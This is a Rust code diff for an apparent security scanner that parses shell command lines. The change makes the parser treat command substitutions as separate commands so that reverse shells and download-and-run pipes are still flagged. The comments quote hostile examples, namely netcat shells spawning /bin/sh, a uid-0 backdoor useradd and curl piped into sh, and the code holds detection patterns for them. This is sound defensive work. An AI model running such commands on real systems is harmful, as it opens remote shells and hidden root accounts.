@@ -214,24 +214,48 @@ fn segments(line: &str) -> Vec<Segment> {
     shell_words(line, true)
 }
 
+/// What stands for a command substitution in the word of the command around it: an unknown value,
+/// read as a bare variable is (`python3 $(true) -c …` still has its code option).
+const SUBSTITUTED: &str = "$_";
+
+/// A substitution or a parenthesis open in [`shell_words`].
+enum Open {
+    /// `$(…)`, a backquote, `<(…)` or `>(…)`: the command around it waits with its words, the word
+    /// it was in, whether it was piped and whether a double quote goes on after it.
+    Substitution { closer: char, words: Vec<String>, cur: String, piped: bool, in_double: bool, first: usize },
+    /// `(…)`: a command of its own, as written.
+    Group,
+}
+
+/// The program a substitution names when it only looks one up: `$(which nc)`, `$(command -v nc)`.
+fn looked_up(words: &[String]) -> Option<&str> {
+    match words {
+        [which, name] if which == "which" => Some(name),
+        [command, v, name] if command == "command" && (v == "-v" || v == "-V") => Some(name),
+        [ty, p, name] if ty == "type" && p == "-P" => Some(name),
+        _ => None,
+    }
+}
+
 /// The one reader of words for [`segments`] and [`split_quoted`]: a quote (`"` or `'`) holds spaces
 /// and is taken away. Without `operators`, nothing else is special (no backslash, no substitution)
 /// and all the line's words are one command. With `operators`, the line is also split into commands
-/// at `;`, `&&`, `||`, `&` and `|`, and at `(`, `)`, `$(` and backquotes outside single quotes (in
-/// double quotes only `$(` and backquotes start a command), so that `(nc -e /bin/sh x) &` and
-/// `x=$(python3 -c …)` are read as written out; a backslash outside quotes keeps the next character
-/// as it is (`py\thon3` is `python3`), and a run of `!` before a command's first word is left out.
-/// (`substitution::commands` reads a line as the shell does, and `redact::split` keeps the quotes and
-/// where each word stands: they answer other questions, and read some lines differently on purpose.)
+/// at `;`, `&&`, `||`, `&` and `|`, and a parenthesis outside quotes is a command of its own. A
+/// command substitution (`$(…)`, backquotes, also in double quotes, and `<(…)`, `>(…)`) is read as a
+/// command of its own, and the command around it goes on after it with an unknown word where it
+/// stood (`a$(x)b` is one word), so that `useradd -p $(openssl passwd x) -o -u 0 evil` keeps its
+/// options; `$(which nc)` first in a command stands for `nc`. A backslash outside quotes keeps the
+/// next character as it is (`py\thon3` is `python3`), and a run of `!` before a command's first word
+/// is left out. (`substitution::commands` reads a line as the shell does, and `redact::split` keeps
+/// the quotes and where each word stands: they answer other questions, and read some lines
+/// differently on purpose.)
 fn shell_words(line: &str, operators: bool) -> Vec<Segment> {
     let mut out = Vec::new();
     let mut words: Vec<String> = Vec::new();
     let mut cur = String::new();
     let mut quote: Option<char> = None;
     let mut piped_next = false;
-    // the substitutions and parentheses open here: what closes each, and whether a double quote
-    // goes on after it
-    let mut open: Vec<(char, bool)> = Vec::new();
+    let mut open: Vec<Open> = Vec::new();
     let mut chars = line.chars().peekable();
     let end_word = |words: &mut Vec<String>, cur: &mut String| {
         if !cur.is_empty() {
@@ -248,15 +272,56 @@ fn shell_words(line: &str, operators: bool) -> Vec<Segment> {
             out.push(Segment { words: std::mem::take(words), piped });
         }
     };
+    // a substitution opens: the command around it waits
+    let begin = |open: &mut Vec<Open>,
+                 out: &Vec<Segment>,
+                 words: &mut Vec<String>,
+                 cur: &mut String,
+                 piped: &mut bool,
+                 closer: char,
+                 in_double: bool| {
+        open.push(Open::Substitution {
+            closer,
+            words: std::mem::take(words),
+            cur: std::mem::take(cur),
+            piped: std::mem::take(piped),
+            in_double,
+            first: out.len(),
+        });
+    };
+    // a substitution closes: its command ends, and the one around it goes on with a word for it
+    let finish = |open: Open,
+                  out: &mut Vec<Segment>,
+                  words: &mut Vec<String>,
+                  cur: &mut String,
+                  piped: &mut bool,
+                  quote: &mut Option<char>| {
+        let Open::Substitution { words: outer, cur: outer_cur, piped: outer_piped, in_double, first, .. } = open else {
+            return;
+        };
+        end_command(out, words, cur, *piped);
+        let found = (out.len() == first + 1).then(|| looked_up(&out[first].words)).flatten();
+        let stands = match found {
+            Some(name) if outer.is_empty() && outer_cur.is_empty() => name.to_string(),
+            // an empty substitution (``) gives nothing: ``usermod is usermod
+            _ if out.len() == first => String::new(),
+            _ => SUBSTITUTED.to_string(),
+        };
+        *words = outer;
+        *cur = outer_cur;
+        cur.push_str(&stands);
+        *piped = outer_piped;
+        if in_double {
+            *quote = Some('"');
+        }
+    };
     while let Some(c) = chars.next() {
         match quote {
             Some('"') if operators && (c == '`' || c == '$' && chars.peek() == Some(&'(')) => {
                 if c == '$' {
                     chars.next();
                 }
-                end_command(&mut out, &mut words, &mut cur, piped_next);
-                piped_next = false;
-                open.push((if c == '`' { '`' } else { ')' }, true));
+                begin(&mut open, &out, &mut words, &mut cur, &mut piped_next, if c == '`' { '`' } else { ')' }, true);
                 quote = None;
             }
             Some(q) if c == q => quote = None,
@@ -280,24 +345,32 @@ fn shell_words(line: &str, operators: bool) -> Vec<Segment> {
                 }
                 piped_next = pipe;
             }
-            None if operators && (c == '(' || c == ')' || c == '`' || c == '$' && chars.peek() == Some(&'(')) => {
-                if c == '$' {
+            None if operators && matches!(open.last(), Some(Open::Substitution { closer, .. }) if *closer == c) => {
+                if let Some(top) = open.pop() {
+                    finish(top, &mut out, &mut words, &mut cur, &mut piped_next, &mut quote);
+                }
+            }
+            None if operators && (c == '`' || matches!(c, '$' | '<' | '>') && chars.peek() == Some(&'(')) => {
+                if c != '`' {
                     chars.next();
                 }
+                begin(&mut open, &out, &mut words, &mut cur, &mut piped_next, if c == '`' { '`' } else { ')' }, false);
+            }
+            None if operators && (c == '(' || c == ')') => {
                 end_command(&mut out, &mut words, &mut cur, piped_next);
                 piped_next = false;
-                let closes = open.last().is_some_and(|(closer, _)| *closer == c);
-                if closes {
-                    let (_, in_double) = open.pop().unwrap_or((c, false));
-                    if in_double {
-                        quote = Some('"');
-                    }
-                } else if c != ')' {
-                    open.push((if c == '`' { '`' } else { ')' }, false));
+                if c == '(' {
+                    open.push(Open::Group);
+                } else if matches!(open.last(), Some(Open::Group)) {
+                    open.pop();
                 }
             }
             None => cur.push(c),
         }
+    }
+    // what is still open closes at the end of the line
+    while let Some(top) = open.pop() {
+        finish(top, &mut out, &mut words, &mut cur, &mut piped_next, &mut quote);
     }
     end_command(&mut out, &mut words, &mut cur, piped_next);
     out
@@ -402,9 +475,28 @@ pub(super) fn reads_code_from_stdin(program: &str, args: &[String]) -> bool {
     true
 }
 
+/// Does netcat in this command run a program: `-e`, `-c`, `--exec`, `--sh-exec`, `--lua-exec`, or
+/// combined as in `-lvpe /bin/sh`? The options must be netcat's own: in `sh -c 'echo x | nc -U
+/// socket | sh'` the -c is the shell's (cloud-init writes its units like that). A later netcat's
+/// arguments in the same command are also the first one's.
+fn netcat_runs_a_program(words: &[String]) -> bool {
+    let Some(at) = words.iter().position(|w| NETCATS.contains(&crate::procinfo::basename(w))) else {
+        return false;
+    };
+    let after = &words[at + 1..];
+    after.iter().enumerate().any(|(i, a)| {
+        let next = after.get(i + 1);
+        ["-e", "-c", "--exec", "--sh-exec", "--lua-exec"].contains(&a.as_str())
+            || a.starts_with('-')
+                && !a.starts_with("--")
+                && a.ends_with('e')
+                && next.is_some_and(|next| next.starts_with("/bin") || next.starts_with("/usr/bin"))
+    })
+}
+
 /// Does the line pipe something into a shell or an interpreter that runs it?
-fn pipes_into_code(line: &str) -> bool {
-    all_segments(line)
+fn pipes_into_code(segmented: &[Segment]) -> bool {
+    segmented
         .iter()
         .filter(|s| s.piped)
         .any(|s| program_and_arguments(&s.words).is_some_and(|(program, args)| reads_code_from_stdin(program, args)))
@@ -412,9 +504,9 @@ fn pipes_into_code(line: &str) -> bool {
 
 /// Does a word of the line decode base64 or hex at run time: `base64 -d`, `-D` or `--decode`,
 /// `openssl base64 -d`, `openssl enc -d -a`, `xxd -r`, `basenc --decode`? Gives (base64 or openssl decoding, hex decoding).
-fn decodes(line: &str) -> (bool, bool) {
+fn decodes(segmented: &[Segment]) -> (bool, bool) {
     let (mut base64, mut hex) = (false, false);
-    for segment in all_segments(line) {
+    for segment in segmented {
         let Some((program, args)) = program_and_arguments(&segment.words) else { continue };
         let has = |flags: &[&str]| args.iter().any(|a| flags.contains(&a.as_str()));
         // combined short options such as -di or -Dw0
@@ -446,9 +538,6 @@ fn calls(lower: &str, needle: &str) -> bool {
 
 /// The names netcat is installed under.
 const NETCATS: [&str; 5] = ["nc", "ncat", "netcat", "nc.traditional", "nc.openbsd"];
-
-/// What ends a command on a line, as a word of its own.
-const SEPARATORS: [&str; 5] = ["|", "||", "&&", ";", "&"];
 
 /// The longest line that is analyzed whole (1 MiB). A history file or a script may hold a longer
 /// one; then only its beginning is analyzed, and the scan says so as a gap.
@@ -1036,7 +1125,9 @@ pub fn analyze_command(cmd: &str, cfg: &Config) -> Vec<CmdIssue> {
         "ls", "cat", "tar", "cp", "mv", "rsync", "du", "find", "grep", "chown", "chmod", "mkdir", "rm", "test", "[",
         "stat", "touch", "ln", "df", "echo", "printf", "cd", "head", "tail",
     ];
-    let home_runs = all_segments(cmd).iter().any(|s| {
+    // the line's commands, read once: a substitution's own and the one around it apart
+    let segmented = all_segments(cmd);
+    let home_runs = segmented.iter().any(|s| {
         s.words.iter().any(|w| w.contains("/home/"))
             && !program_and_arguments(&s.words).is_some_and(|(program, _)| READS_FILES.contains(&program))
     });
@@ -1045,7 +1136,7 @@ pub fn analyze_command(cmd: &str, cfg: &Config) -> Vec<CmdIssue> {
     }
 
     // decoding and obfuscation
-    let (decodes_base64, decodes_hex) = decodes(cmd);
+    let (decodes_base64, decodes_hex) = decodes(&segmented);
     if lower.contains("base64 -d")
         || lower.contains("base64 --decode")
         || lower.contains("b64decode")
@@ -1079,39 +1170,12 @@ pub fn analyze_command(cmd: &str, cfg: &Config) -> Vec<CmdIssue> {
     if cmd.contains("/dev/tcp/") || cmd.contains("/dev/udp/") {
         add(Severity::Critical, "uses /dev/tcp or /dev/udp (bash networking, typical reverse shell)");
     }
-    // quotes around words must not hide them: sh -c 'curl ... | sh'
-    // and parentheses or backquotes must not hide a command either: `(nc -e /bin/sh x) &`, `$(curl x)`
-    let opened = cmd.replace("$(", " ; ").replace(['(', ')', '`'], " ; ");
-    let tokens: Vec<&str> = opened.split_whitespace().map(|t| t.trim_matches(|c| c == '\'' || c == '"')).collect();
-    let has_tool = |names: &[&str]| tokens.iter().any(|t| names.contains(&crate::procinfo::basename(t)));
-    // the options must be netcat's own: "sh -c 'echo x | nc -U socket | sh'" gives -c to the shell
-    // (cloud-init writes its units like that)
-    // One pass: the arguments of a later netcat in the same command are also those of the first, so
-    // it is enough to know whether a netcat came before in this command.
-    let mut after_netcat = false;
-    let mut netcat_runs_a_program = false;
-    for (i, a) in tokens.iter().enumerate() {
-        if SEPARATORS.contains(a) {
-            after_netcat = false;
-            continue;
-        }
-        if after_netcat {
-            let next = tokens.get(i + 1).filter(|next| !SEPARATORS.contains(*next));
-            // "-e", "-c", "--exec", "--sh-exec", and combined as in "-lvpe /bin/sh"
-            if ["-e", "-c", "--exec", "--sh-exec", "--lua-exec"].contains(a)
-                || a.starts_with('-')
-                    && !a.starts_with("--")
-                    && a.ends_with('e')
-                    && next.is_some_and(|next| next.starts_with("/bin") || next.starts_with("/usr/bin"))
-            {
-                netcat_runs_a_program = true;
-                break;
-            }
-        }
-        if NETCATS.contains(&crate::procinfo::basename(a)) {
-            after_netcat = true;
-        }
-    }
+    // quotes, parentheses and substitutions must not hide a command (`sh -c 'curl … | sh'`,
+    // `(nc -e /bin/sh x) &`, `nc $(cat /tmp/ip) 443 -e /bin/sh`)
+    let has_tool = |names: &[&str]| {
+        segmented.iter().any(|s| s.words.iter().any(|w| names.contains(&crate::procinfo::basename(w))))
+    };
+    let netcat_runs_a_program = segmented.iter().any(|s| netcat_runs_a_program(&s.words));
     if netcat_runs_a_program {
         add(Severity::Critical, "netcat with -e/-c (starts a shell over the network)");
     }
@@ -1124,7 +1188,7 @@ pub fn analyze_command(cmd: &str, cfg: &Config) -> Vec<CmdIssue> {
     let downloads = has_tool(&["curl", "wget", "fetch", "tftp", "lwp-download"]);
     // a pipe into a shell or an interpreter that runs what comes in; a filter (`| python3 -m json.tool`,
     // `| perl -pe '...'`, `| sh script.sh`) takes it as data
-    let pipes_to_shell = pipes_into_code(cmd);
+    let pipes_to_shell = pipes_into_code(&segmented);
     if downloads && pipes_to_shell || super::substitution::runs_downloaded(cmd) {
         add(Severity::Critical, "downloads and runs code directly (curl/wget | sh)");
     } else if pipes_to_shell {
